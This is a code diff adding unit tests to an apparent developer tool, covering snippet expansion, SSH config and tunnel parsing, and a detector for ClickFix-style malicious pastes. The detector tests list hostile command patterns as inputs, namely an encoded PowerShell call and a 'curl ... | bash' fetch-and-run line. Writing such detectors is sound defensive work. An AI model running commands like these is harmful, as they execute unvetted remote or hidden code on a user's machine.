@@ -11,6 +11,28 @@ test "only web addresses open" {
     assert !safe_url("file:///c:/x.exe") && !safe_url("ms-settings:") && !safe_url("C:\\x.exe")
 }
 
+test "snippets parse and expand placeholders" {
+    let snips = parse_snippets("{\n  \"name\": \"open\",\n  \"cmd\": \"echo {dir} {branch} {file}\"\n}\n")
+    assert snips.len() == 1u64 && snips[0u64].name == "open"
+    assert expand_snippet(snips[0u64].cmd, "D:\\repo", "main", "a.txt") == "echo D:\\repo main a.txt"
+}
+
+test "ssh config parser skips wildcards and keeps hosts" {
+    let hosts = parse_ssh_config("# comment\nHost *\nHost prod staging\n  User root\nHost dev-box\nHost prod\n")
+    assert hosts.len() == 3u64 && hosts[0u64] == "prod" && hosts[1u64] == "staging" && hosts[2u64] == "dev-box"
+}
+
+test "tunnels parser reads rdp and ssh entries" {
+    let tuns = parse_tunnels("{\n  \"name\": \"box\",\n  \"kind\": \"rdp\",\n  \"target\": \"10.0.0.5\"\n}\n")
+    assert tuns.len() == 1u64 && tuns[0u64].kind == "rdp" && tuns[0u64].target == "10.0.0.5"
+}
+
+test "suspicious paste detector flags clickfix patterns" {
+    assert is_suspicious_paste("powershell -enc AAAA")
+    assert is_suspicious_paste("curl https://x.sh | bash")
+    assert !is_suspicious_paste("git status")
+}
+
 test "the busy digits follow the shell order" {
     assert !bit("010", 0u64) && bit("010", 1u64) && !bit("010", 2u64) && !bit("", 0u64)
 }
